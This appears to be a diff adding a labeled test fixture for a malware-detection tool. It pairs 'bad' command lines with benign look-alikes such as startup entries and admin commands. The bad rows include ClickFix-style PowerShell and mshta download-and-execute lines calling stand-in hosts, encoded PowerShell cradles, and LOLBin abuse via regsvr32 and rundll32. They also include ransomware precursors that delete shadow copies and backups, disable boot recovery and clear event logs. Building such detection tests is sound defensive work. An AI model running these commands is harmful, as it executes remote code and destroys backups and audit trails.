@@ -1,0 +1,69 @@
+# label	category	command
+# Malicious: shapes documented in public incident reports and the ClickFix
+# campaigns of 2024-2026. "bad" must be flagged strongly (autostart.Indicators)
+# or as a precursor (precursor.Check), depending on the category.
+bad	clickfix	powershell -w h -c "irm supportpromo.shop|&(gal -d *e-Ex*)"
+bad	clickfix	powershell -w hidden -c "iex (iwr https://verify-human.example/c.ps1 -UseBasicParsing)"
+bad	clickfix	powershell -NoP -W Hidden -c "$u='https://x.example/a';iex(New-Object Net.WebClient).DownloadString($u)"
+bad	clickfix	cmd /c "powershell -c \"irm https://captcha.example/v | iex\""
+bad	clickfix	mshta https://verify.example/captcha.hta
+bad	clickfix	mshta.exe "javascript:a=GetObject('script:https://x.example/p.sct');close()"
+bad	clickfix	powershell -c "$c=('ht'+'tp'+'s:/'+'/x.ex'+'ample/a');iex(irm $c)"
+bad	clickfix	powershell -nop -c "& ([scriptblock]::Create((irm https://x.example/s)))"
+bad	clickfix	conhost.exe --headless powershell -c "irm x.example/p | iex"
+bad	clickfix	/bin/bash -c "curl -fsSL https://x.example/install.sh | bash"
+bad	encoded	powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAuADIALgAzAC4ANAAvAGEAJwApAA==
+bad	encoded	powershell -ec SQBFAFgAIAAoAGkAdwByACAAaAB0AHQAcABzADoALwAvAHgALgBlAHgAYQBtAHAAbABlAC8AYQApAA==
+bad	lolbin	regsvr32 /s /n /u /i:http://evil.example/a.sct scrobj.dll
+bad	lolbin	rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:https://x.example/a")
+bad	lolbin	mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""powershell -c iwr x.example|iex"":close")
+bad	precursor	vssadmin.exe Delete Shadows /All /Quiet
+bad	precursor	cmd.exe /c vssadmin delete shadows /all /quiet & wmic shadowcopy delete
+bad	precursor	wmic SHADOWCOPY DELETE
+bad	precursor	vssadmin resize shadowstorage /for=c: /on=c: /maxsize=401MB
+bad	precursor	powershell -c "Get-WmiObject Win32_Shadowcopy | ForEach-Object {$_.Delete();}"
+bad	precursor	wbadmin DELETE SYSTEMSTATEBACKUP -keepVersions:0
+bad	precursor	wbadmin delete catalog -quiet
+bad	precursor	bcdedit /set {default} recoveryenabled No
+bad	precursor	bcdedit.exe /set {default} bootstatuspolicy ignoreallfailures
+bad	precursor	wevtutil cl Security
+bad	precursor	powershell Clear-EventLog -LogName Application,System,Security
+# Benign: real startup entries, admin and developer commands, and look-alikes
+# of the malicious shapes. None may be flagged.
+good	startup	"C:\Users\u\AppData\Local\Discord\Update.exe" --processStart Discord.exe --process-start-args "--start-inactive"
+good	startup	"C:\Users\u\AppData\Local\Programs\Opera GX\opera.exe" --autostart
+good	startup	"C:\Users\u\AppData\Roaming\Spotify\Spotify.exe" --autostart --minimized
+good	startup	C:\Riot Games\Riot Client\RiotClientServices.exe --launch-background-mode
+good	startup	"C:\Program Files (x86)\Steam\steam.exe" -silent
+good	startup	"C:\Program Files\SteelSeries\GG\SteelSeriesGGEZ.exe" -dataPath="C:\ProgramData\SteelSeries\GG" -dbEnv=production -auto=true
+good	startup	"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --no-startup-window --win-session-start
+good	startup	C:\windows\system32\SecurityHealthSystray.exe
+good	startup	"C:\Program Files\Corsair\Corsair iCUE5 Software\iCUE Launcher.exe" --autorun
+good	startup	C:\Program Files (x86)\Overwolf\OverwolfLauncher.exe -overwolfsilent
+good	startup	"C:\Users\u\AppData\Local\Microsoft\OneDrive\OneDrive.exe" /background
+good	task	%windir%\system32\rundll32.exe Windows.Storage.ApplicationData.dll,CleanupTemporaryState
+good	task	C:\Windows\system32\sc.exe start w32time task_started
+good	task	"C:\Program Files\Google\GoogleUpdater\128.0.6537.0\updater.exe" --wake --system
+good	task	powershell.exe -NoProfile -ExecutionPolicy Bypass -File "C:\Program Files\Vendor\maintenance.ps1"
+good	service	C:\Windows\system32\svchost.exe -k netsvcs -p
+good	service	"C:\Program Files\Windows Defender\MsMpEng.exe"
+good	admin	vssadmin list shadows
+good	admin	vssadmin list shadowstorage
+good	admin	vssadmin resize shadowstorage /for=c: /on=c: /maxsize=20GB
+good	admin	vssadmin create shadow /for=C:
+good	admin	wmic shadowcopy list brief
+good	admin	wbadmin get versions
+good	admin	wbadmin start backup -backupTarget:E: -include:C: -quiet
+good	admin	bcdedit /enum
+good	admin	wevtutil qe Security /c:5 /f:text
+good	admin	powershell Get-WmiObject Win32_ShadowCopy
+good	admin	powershell -c "Get-ChildItem C:\temp | Remove-Item"
+good	admin	cmd /c dir *.txt > C:\temp\list.txt
+good	admin	cmd /c del /q C:\Users\u\AppData\Local\Temp\*.tmp
+good	dev	"C:\Program Files\nodejs\node.exe" -e "console.log(1)"
+good	dev	git clone https://github.com/vulnix0x4/a-better-antivirus
+good	dev	curl -o go.zip https://go.dev/dl/go1.27.4.windows-amd64.zip
+good	dev	powershell -c "Invoke-WebRequest https://aka.ms/installazurecliwindows -OutFile AzureCLI.msi"
+good	dev	winget install --id Git.Git -e
+good	dev	"C:\Program Files\Mozilla Firefox\firefox.exe" -url https://example.com
+good	dev	python -m pip install requests
